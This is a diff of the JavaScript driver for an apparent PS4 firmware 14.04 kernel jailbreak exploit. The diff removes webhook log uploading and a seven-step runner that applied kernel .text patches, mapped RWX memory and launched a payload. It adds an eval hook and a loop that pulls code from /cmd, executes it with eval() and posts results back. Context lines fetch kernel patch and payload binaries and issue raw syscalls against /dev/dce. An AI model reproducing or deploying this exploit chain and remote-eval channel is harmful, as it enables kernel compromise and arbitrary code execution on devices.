@@ -1,73 +1,16 @@
 // Keep this specifier byte-for-byte identical to mem.js.  A distinct URL
 // creates a second ES-module instance and prevents promotion from releasing
 // the bootstrap carrier owned by establishPrimitive().
-import { establishPrimitive, fakeCellReleased } from "./core.js";
+import { establishPrimitive, fakeCellReleased } from "./core.js?v=10";
 import { installWindowP, pairStatus } from "./mem.js";
 import { int64 } from "./int64.js";
-import { offsetsFor } from "./ps4_offsets.js";
+import { offsetsFor } from "./ps4_offsets.js?v=fw1404_01";
 
-const outEl = document.getElementById("console");
-const scrollEl = document.getElementById("DebugConsole") || outEl;
-const stateEl = document.getElementById("state") || outEl;
-var payload_path = sessionStorage.getItem("payload_path");
-const elfldr_path = './includes/payloads/Bins/elfldr.bin';
-var isElfPayload = isPayloadElf(payload_path);
-
+const outEl = document.getElementById("out");
+const stateEl = document.getElementById("state");
 const lines = [];
-const HAS_WEBHOOK = typeof window.__grSendWebhook === "function";
-const WEBHOOK_CK = HAS_WEBHOOK && window.__gr1404WebhookCk === true;
-const fullLines = HAS_WEBHOOK ? (window.__grJbLines ? window.__grJbLines.slice() : []) : null;
-let fullChars = fullLines ? fullLines.join("\n").length : 0;
-const FULL_MAX_LINES = 2000;
-const FULL_MAX_CHARS = 240000;
-const ckBuf = WEBHOOK_CK ? [] : null;
-const CK_FLUSH_TAGS = {
-    BOOT: 1, NEIGHBOURHOOD: 1, "GATE-IMPORT": 1, "V-654": 1,
-    "WRAP-655": 1, "SWEEP-654": 1, "KX0-HUNT": 1, "KXW0-SYSENT": 1,
-    TEARDOWN: 1, EXC: 1, FATAL: 1, HALT: 1, END: 1,
-};
-const t0Ms = Date.now();
-function readQueryString() {
-    return location.search || location.hash.slice(1) || window.__gr1404Query || "";
-}
-const INIT_PARAMS = new URLSearchParams(readQueryString());
-const SHOW_LOG = true;
-const TELEMETRY = INIT_PARAMS.get("telemetry") === "1";
-const VERBOSE = INIT_PARAMS.get("verbose") === "1";
-if (HAS_WEBHOOK) {
-    try {
-        window.addEventListener("error", function (ev) {
-            _recordFull("WIN-ERROR  " + ((ev && ev.message) || "unknown")
-                + (ev && ev.filename ? " @" + ev.filename + ":" + ev.lineno : ""));
-        });
-    } catch (e) { }
-}
-function _recordFull(entry) {
-    if (!fullLines) return;
-    const dt = ((Date.now() - t0Ms) / 1000).toFixed(2) + "s";
-    const stamped = "[" + dt + "] " + entry;
-    if (fullLines.length < FULL_MAX_LINES && fullChars + stamped.length <= FULL_MAX_CHARS) {
-        fullLines.push(stamped);
-        fullChars += stamped.length + 1;
-    } else if (fullLines.length === FULL_MAX_LINES) {
-        fullLines.push("[log truncated at " + FULL_MAX_LINES + " lines]");
-    }
-}
-function _buildWebhookPayload(header, includeTail) {
-    const src = fullLines && fullLines.length ? fullLines : lines;
-    const head = "UA: " + navigator.userAgent
-        + "\nURL: " + location.pathname + (location.search ? location.search : "")
-        + "\nLines: " + src.length + "\n\n";
-    let content = header + " (" + src.length + " lines)";
-    if (includeTail && src.length) {
-        const tail = src.slice(-14).join("\n").replace(/```/g, "'''").slice(-1500);
-        content += "\n```\n" + tail + "\n```";
-    }
-    return { content: content, fileText: head + src.join("\n") };
-}
 
 function post(tag, detail) {
-    if (!TELEMETRY) return;
     try {
         const x = new XMLHttpRequest();
         x.open("POST", "t", true);
@@ -76,6 +19,8 @@ function post(tag, detail) {
              + "&detail=" + encodeURIComponent(String(detail == null ? "" : detail)));
     } catch (e) { }
 }
+
+const VERBOSE = new URLSearchParams(location.search).get("verbose") === "1";
 
 const PROSE = [
     / -- /, /\.\s/, /,\s+(which|so|and that|because|since|as that)\s/,
@@ -96,14 +41,8 @@ function terse(s) {
     return s;
 }
 function mark(tag, detail) {
-    _markLine(tag, detail);
-    post(tag, detail);
-}
-function _markLine(tag, detail) {
     detail = terse(detail);
-    const entry = tag + (detail == null || detail === "" ? "" : "  " + detail);
-    lines.push(entry);
-    _recordFull(entry);
+    lines.push(tag + (detail == null || detail === "" ? "" : "  " + detail));
     const esc = function (t) {
         return String(t).replace(/&/g, "&amp;").replace(/</g, "&lt;")
                         .replace(/>/g, "&gt;");
@@ -114,54 +53,21 @@ function _markLine(tag, detail) {
     // on the PS4 WebProcess's small JS/DOM heap a long session ends in an
     // out-of-memory kill. Append one text node, keep a fixed window, never
     // parse HTML.
-    const LOGMAX = 250;
+    const LOGMAX = 160;
     if (lines.length > LOGMAX) lines.splice(0, lines.length - LOGMAX);
     const lastLine = lines[lines.length - 1];
     const cls = /FAIL|ERROR|THREW|MISMATCH|WRONG|MISSING|TIMEOUT|NOT-FOUND/i.test(lastLine) ? "bad"
               : /SKIP|GAP|WOULD-HAVE-WON|WARN/i.test(lastLine) ? "warn"
               : /OK|PROVEN|READY|pass|BASELINE/i.test(lastLine) ? "ok" : "";
-    if (SHOW_LOG && outEl) {
-        const span = document.createElement("span");
-        if (cls) span.className = cls;
-        span.textContent = lastLine + String.fromCharCode(10);
-        outEl.appendChild(span);
-        while (outEl.childNodes.length > LOGMAX) outEl.removeChild(outEl.firstChild);
-        scrollEl.scrollTop = scrollEl.scrollHeight;
-    }
+    const span = document.createElement("span");
+    if (cls) span.className = cls;
+    span.textContent = lastLine + String.fromCharCode(10);
+    outEl.appendChild(span);
+    while (outEl.childNodes.length > LOGMAX) outEl.removeChild(outEl.firstChild);
+    outEl.scrollTop = outEl.scrollHeight;
+    post(tag, detail);
 }
-function markQuiet(tag, detail) { _markLine(tag, detail); }
-function state(t, c) {
-    if (!stateEl) return;
-    stateEl.textContent = t;
-    stateEl.className = c || "";
-}
-let uiFinished = false;
-function finishStage1404(ok, msg) {
-    if (uiFinished) return;
-    uiFinished = true;
-    if (msg) state(msg, ok ? "ok" : "bad");
-    if (HAS_WEBHOOK && !window.__grWebhookSent) {
-        window.__grWebhookSent = true;
-        try {
-            const label = ok ? "OK" : "FAIL";
-            const pld = _buildWebhookPayload(
-                "PS4 14.04 | " + label + (msg ? " | " + msg : ""),
-                true
-            );
-            window.__grSendWebhook(
-                pld.content,
-                pld.fileText,
-                "ps4-1404-" + (ok ? "ok" : "fail") + ".txt",
-                false
-            );
-        } catch (e) { }
-    }
-    if (typeof window.__finishUI === "function") {
-        try { window.__finishUI(!!ok); } catch (e) { }
-    } else if (!SHOW_LOG && document.body) {
-        document.body.classList.add(ok ? "done" : "fail");
-    }
-}
+function state(t, c) { stateEl.textContent = t; stateEl.className = c || ""; }
 
 let passCount = 0, failCount = 0;
 function check(name, ok, detail) {
@@ -314,19 +220,12 @@ function makeRpc(worker) {
     let worker = null;
     let p = null, sc = null, stubOf = null;
     try {
-        const params = new URLSearchParams(readQueryString());
+        const params = new URLSearchParams(location.search);
         const H1_SAFE = params.get("h1") === "1";
         // Keep this separate from the existing `attempts` kernel-race knob.
         const primitiveAttemptsText = params.get("primattempts") || "";
         const primitiveAttempts = /^[1-6]$/.test(primitiveAttemptsText)
             ? parseInt(primitiveAttemptsText, 10) : 6;
-        const payloadLabel = payload_path;
-        markQuiet("INIT-1404",
-            "h1=" + params.get("h1") + " repl=" + params.get("repl")
-            + " slots=" + params.get("slots") + " prim=" + primitiveAttempts
-            + " payload=" + payload_path
-            + " src=" + (location.search ? "search" : location.hash ? "hash" : "fallback")
-            + (window.__gr1404ReplaceErr ? " replaceErr=" + window.__gr1404ReplaceErr : ""));
         if (H1_SAFE)
             mark("H1-SAFE-MODE", "WebProcess userland evidence only; patch/payload fetch disabled");
 
@@ -334,7 +233,9 @@ function makeRpc(worker) {
         const fwKey = fwResolved.key;
         // off.kpatch wins when a firmware shares another's kernel and therefore
         // its blob -- 12.02 uses 1200.bin. Otherwise derive it from the key.
-        const kpatchName = "src/kpatches/" + fwKey.replace(".", "") + ".bin";
+        const kpatchName = fwResolved.off && fwResolved.off.kpatch
+            ? "patches/" + fwResolved.off.kpatch
+            : fwKey ? "patches/" + fwKey.replace(".", "") + ".bin" : null;
         let kpatch = null;
         try {
             if (!H1_SAFE && kpatchName) {
@@ -366,7 +267,7 @@ function makeRpc(worker) {
         let payload = null;
         try {
             if (!H1_SAFE) {
-                const prsp = await fetch(payload_path);
+                const prsp = await fetch("payload.bin");
                 if (prsp.ok) payload = new Uint8Array(await prsp.arrayBuffer());
             }
         } catch (e) {
@@ -926,7 +827,7 @@ function makeRpc(worker) {
                     if (typeof v === "object" && "i32" in v && "lo" in v) return "sc i32=" + v.i32 + " lo=" + (v.lo >>> 0).toString(16) + " hi=" + ((v.hi || 0) >>> 0).toString(16);
                     if (typeof v === "object" && v.addr) return "buf@" + v.addr;
                     return JSON.stringify(v);
-                } catch (e) { return "SER-ERR:" + (e && e.message ? e.message : e); }
+                } catch (e) { return String(v); }
             };
             let dfd = -1;
             const dceopen = function () { const pb = alloc(0x20); const s = "/dev/dce"; pb.u8.fill(0); for (let i = 0; i < s.length; i++) pb.u8[i] = s.charCodeAt(i) & 0xff; dfd = sc(SYS.open, pb.addr, 2, 0).i32; return dfd; };
@@ -17638,7 +17539,7 @@ function makeRpc(worker) {
             // wire the Poops worker so a 2nd thread can fire syscalls (for the dce op0||op1 race)
             let fireWorkerAsync = null, workerRet = null;
             try {
-                worker = new Worker("src/slopkit-blackpool/js/rpc_worker.js");
+                worker = new Worker("rpc_worker.js?v=fw1400_01");
                 rpc = makeRpc(worker);
                 await rpc("ping");
                 const markerArr = await rpc("init", SENT_LO, SENT_HI);
@@ -18866,179 +18767,42 @@ function makeRpc(worker) {
                 + " | rOpen(n) rSpray(lo,hi) rFree() reclaimLeak(id,spin,lo,hi)"
                 + " | UDP512 DEVICE-CONFIRMED/NORMAL-GROOM-NOT-UAF: u512Open(n) u512Spray(len,lo,hi)"
                 + " u512Hole(start,step) u512Status() u512Close()");
-            // Native 7-step gated runner (ported from saudid0s/1404hen serve_1404.py).
-            // Runs standalone against the host static files and cache.appcache with no
-            // external /cmd or /result server.
-            if (typeof window.__cleanBar === "function") {
-                try { window.__cleanBar(); } catch (e) { }
-            }
-            if (window.__1404Done) {
-                markQuiet("JB-SKIP", "already ran -- cold boot between attempts");
-                finishStage1404(false, "already ran -- cold boot and retry");
-                await new Promise(function () { });
-            }
-            window.__1404Done = true;
-
-            const JB_STAGES = [
-                ["kernel chain + .text patches", "src/slopkit-blackpool/js/stages/01_fire_bh.js", null,
-                    ['"JLE":true', '"bad":0,"sy_call":true']],
-                ["safe-exit gate", null,
-                    '(function(){return JSON.stringify({safe:window.__SR_SAFE===true,'
-                    + 'verdict:(window.__SR&&window.__SR.VERDICT)||null});})()',
-                    ['"verdict":"SAFE-TO-DIE"']],
-                [payloadLabel + " loader", "src/slopkit-blackpool/js/stages/02_hen_def.js", null, ["H4 ready"]],
-                // Free payload path: read sessionStorage.getItem('payload_path')
-                // at stage time and pass it straight to H4.load(); the loader no
-                // longer demands the baked-in 1404 blob allowlist for it.
-                ["payload allowlist", null,
-                    "(function(){var pp=sessionStorage.getItem('payload_path');"
-                    + "return H4.load(pp);})()", ['"passed":true']],
-                ["map RWX + copy", null, "H4.mapit()", ['"spotBad":0']],
-                ["byte read-back", null, "H4.check()", ['"ready":true']],
-                ["launch", null, "H4.go('LAUNCH')", ['"started":true']],
-            ];
-            const jbCands = function (raw) {
-                const list = [raw];
-                let s = raw;
-                for (let i = 0; i < 4; ++i) {
-                    const t = s.trim();
-                    if (t.length < 2 || t.charAt(0) !== '"' || t.charAt(t.length - 1) !== '"') break;
-                    try { s = JSON.parse(t); } catch (e) { break; }
-                    if (typeof s !== "string") break;
-                    list.push(s);
-                }
-                return list;
-            };
-            const summarizeStep1 = function (v) {
-                if (!v || typeof v !== "object") return { raw: String(v).slice(0, 400) };
-                const z = v.Z && typeof v.Z === "object" ? v.Z : null;
-                const ra = z && (z.RAref || (z.I_phys && z.I_phys.RA));
-                const kx = ra && ra.KX && typeof ra.KX === "object" ? ra.KX : null;
-                const kxw = ra && ra.KXW && typeof ra.KXW === "object" ? ra.KXW : null;
-                const gt = z && z.G_triple && typeof z.G_triple === "object" ? z.G_triple : null;
-                const td = v.Z_teardown && typeof v.Z_teardown === "object" ? v.Z_teardown : null;
-                const sr = window.__SR && typeof window.__SR === "object" ? window.__SR : null;
-                return {
-                    uid: v.uid,
-                    FATAL: v.FATAL || null,
-                    HALTED: v.HALTED || (z && z.HALTED) || null,
-                    EXC: (z && z.EXC) || null,
-                    nb: z && z.A_neighbourhood ? z.A_neighbourhood.opened : null,
-                    gate: z && z.F_GATE ? true : false,
-                    triple: gt ? { rc655: gt.rc655, TRIPLE: gt.TRIPLE, ABORT: gt.ABORT || null, W_after: gt.W_after || null } : null,
-                    freeB: z && z.I_phys ? { FORGED: z.I_phys.FREEB_FORGED, HALTED: z.I_phys.HALTED || null } : null,
-                    kx: kx ? { ok: kx.ok, good: kx.good, bad: kx.bad, alreadyPatched: kx.alreadyPatched || 0, alreadyPatchedAll: !!kx.alreadyPatchedAll, sy_call_now: kx.sy_call_now || null, step: kx.step, EXC: kx.EXC || null } : null,
-                    kxw: kxw ? { ok: kxw.ok, JLE: kxw.JLE, after_evict: kxw.after_evict || null, sy_call: kxw.sy_call || null } : null,
-                    sr: sr ? { SAFE: sr.SAFE, VERDICT: sr.VERDICT, method: sr.method || null, HALT: sr.HALT || null, EXC: sr.EXC || null } : null,
-                    td: td ? { closed: td.closed, nb_closed: td.nb_closed, EXC: td.EXC || null } : null,
-                };
-            };
-            window.__gr1404Log = function (tag, detail) {
-                markQuiet(tag, detail);
-                if (ckBuf) {
-                    const s = tag + (detail == null || detail === "" ? "" : "  " + detail);
-                    ckBuf.push(s);
-                    const base = String(tag).replace(/^AA\d+-/, "");
-                    if (CK_FLUSH_TAGS[base] || ckBuf.length >= 25) {
-                        const chunk = ckBuf.splice(0, ckBuf.length).join("\n");
-                        window.__grSendWebhook(
-                            "PS4 14.04 | CK | " + tag + "\n```\n"
-                                + chunk.replace(/```/g, "'''").slice(-1600) + "\n```",
-                            chunk.length > 1600 ? chunk : null,
-                            "ps4-1404-ck-" + base.toLowerCase() + ".txt",
-                            true
-                        );
-                    }
-                }
-            };
-
-            let allStagesOk = true;
-            let failMsg = "";
-            for (let si = 0; si < JB_STAGES.length; ++si) {
-                const stepNum = si + 1;
-                const label = JB_STAGES[si][0];
-                const stagePath = JB_STAGES[si][1];
-                const lit = JB_STAGES[si][2];
-                const gates = JB_STAGES[si][3];
-                let code = lit;
-                if (stagePath !== null) {
-                    const c = await xhr("GET", stagePath, null);
-                    if (!((c.s === 200 || (c.s === 0 && c.t)) && c.t)) {
-                        failMsg = "step " + stepNum + " (" + label + "): cannot load " + stagePath + " (status " + c.s + ")";
-                        markQuiet("JB" + stepNum + "-FETCH-FAILED", failMsg);
-                        allStagesOk = false;
-                        break;
-                    }
-                    code = c.t;
-                }
-                state("step " + stepNum + "/" + JB_STAGES.length + ": " + label + "...", "warn");
-                markQuiet("JB" + stepNum + "-RUN", label + " (" + code.length + " B)");
-                if (HAS_WEBHOOK && (stepNum === 1 || stepNum === JB_STAGES.length)) {
-                    try {
-                        const snap = _buildWebhookPayload(
-                            "PS4 14.04 | RUNNING | starting step " + stepNum + "/" + JB_STAGES.length + " (" + label + ")",
-                            false
-                        );
-                        await window.__grSendWebhook(
-                            snap.content, snap.fileText, "ps4-1404-pre-step" + stepNum + ".txt", false
-                        );
-                    } catch (e) { }
-                }
-                await new Promise(function (r) { setTimeout(r, stepNum === 1 ? 500 : 20); });
+            // ---- in-page eval hook (static hosting, GitHub Pages) -----------
+            // serve_1404.py pushes commands over /cmd; a static host has no
+            // such endpoint and answers 404. Expose the same eval inside this
+            // closure as window.__gr1404Eval so the page itself can run the
+            // seven gated steps, and tell the two hosts apart by /jbstat
+            // answering JSON (serve_1404.py always does; a static 404 does
+            // not). __gr1404ReplUp arms the page's buttons in static mode,
+            // the way page_alive arms them in server mode.
+            window.__gr1404Eval = async function (code) {
                 let out;
                 try { out = eval(code); if (out && typeof out.then === "function") out = await out; }
                 catch (e) { out = "ERR:" + (e && e.message ? e.message : e); }
-                let raw, good, alreadyPatched = false;
-                if (si === 0) {
-                    // Check step 1 directly on the returned object instead of
-                    // JSON.stringify-ing the full duplicated RA tree (avoids OOM).
-                    const z1 = out && typeof out === "object" && out.Z && typeof out.Z === "object" ? out.Z : null;
-                    const ra1 = z1 && (z1.RAref || (z1.I_phys && z1.I_phys.RA));
-                    const kxw1 = ra1 && ra1.KXW && typeof ra1.KXW === "object" ? ra1.KXW : null;
-                    const ae1 = kxw1 && kxw1.after_evict && typeof kxw1.after_evict === "object" ? kxw1.after_evict : null;
-                    alreadyPatched = !!(ra1 && ra1.KX && ra1.KX.alreadyPatchedAll);
-                    good = !!(kxw1 && kxw1.JLE === true && ae1 && ae1.bad === 0 && ae1.sy_call === true);
-                    // The kernel was patched earlier on this boot (every
-                    // patch site ALREADY holds the patched bytes, including
-                    // the .text jle->jmp safe-exit): nothing left to write,
-                    // so step 1 is good and the chain may continue to load
-                    // the payload.
-                    if (alreadyPatched) {
-                        good = true;
-                        markQuiet("JB1-ALREADY",
-                            "kernel ALREADY patched on this boot -- skips the write, continues");
-                    }
-                    raw = ser(summarizeStep1(out));
-                    markQuiet("JB1-SUMMARY", raw);
-                } else {
-                    raw = ser(out);
-                    const cands = jbCands(raw);
-                    good = gates.every(function (gate) {
-                        return cands.some(function (cand) { return cand.indexOf(gate) !== -1; });
-                    });
+                return out;
+            };
+            let __serverMode = false;
+            try {
+                const st = await xhr("GET", "/jbstat", null);
+                if (st.s === 200) {
+                    try { const j = JSON.parse(st.t); if (j && typeof j === "object") __serverMode = true; }
+                    catch (e) { }
                 }
-                markQuiet("JB" + stepNum + (good ? "-OK" : "-GATE-FAILED"),
-                    label + " gates=" + gates.join(" & ") + " " + (good ? "present" : "ABSENT"));
-                if (!good) {
-                    markQuiet("JB" + stepNum + "-RES", raw.slice(0, 800));
-                    failMsg = alreadyPatched
-                        ? "step 1: kernel already patched (27/27) -- full restart (cold boot) required"
-                        : "step " + stepNum + " (" + label + "): gate failed";
-                    allStagesOk = false;
-                    break;
-                }
+            } catch (e) { }
+            window.__gr1404ReplUp = true;
+            if (!__serverMode) {
+                // Static hosting: park here so the module never unwinds the
+                // primitive; the page drives __gr1404Eval() instead.
+                await new Promise(function () { });
             }
-            if (allStagesOk) {
-                payloadRunning = true;
-                markQuiet("JB-DONE", "all " + JB_STAGES.length + " stages passed -- " + payloadLabel + " started");
-                finishStage1404(true, payloadLabel + " started");
-            } else {
-                markQuiet("JB-FAILED", failMsg);
-                finishStage1404(false, failMsg);
+            for (;;) {
+                const c = await xhr("GET", "/cmd", null);
+                if (c.s !== 200 || !c.t) continue;
+                let out;
+                try { out = eval(c.t); if (out && typeof out.then === "function") out = await out; }
+                catch (e) { out = "ERR:" + (e && e.message ? e.message : e); }
+                await xhr("POST", "/result", ser(out));
             }
-            // Keep the module parked like the original REPL loop so finally
-            // does not unwind worker/expm1 state after kernel stages ran.
-            await new Promise(function () { });
         }
 
         // The standalone legacy probes below are unrelated to the A5 REPL.
@@ -19468,7 +19232,7 @@ function makeRpc(worker) {
             })() + " are available to this process)");
 
         state("wiring the worker...", "warn");
-        worker = new Worker("src/slopkit-blackpool/js/rpc_worker.js");
+        worker = new Worker("rpc_worker.js?v=fw1400_01");
         rpc = makeRpc(worker);
         await rpc("ping");
         const markerArr = await rpc("init", SENT_LO, SENT_HI);
@@ -22594,12 +22358,6 @@ function makeRpc(worker) {
                     : "REPAIRED -- NO REBOOT NEEDED";
                 stateEl.className = "ok";
             } catch (e) { }
-        }
-        if (!uiFinished) {
-            if (typeof window.__cleanBar === "function") {
-                try { window.__cleanBar(); } catch (e) { }
-            }
-            finishStage1404(false, (stateEl && stateEl.textContent) || "exited before stages");
         }
     }
 })();
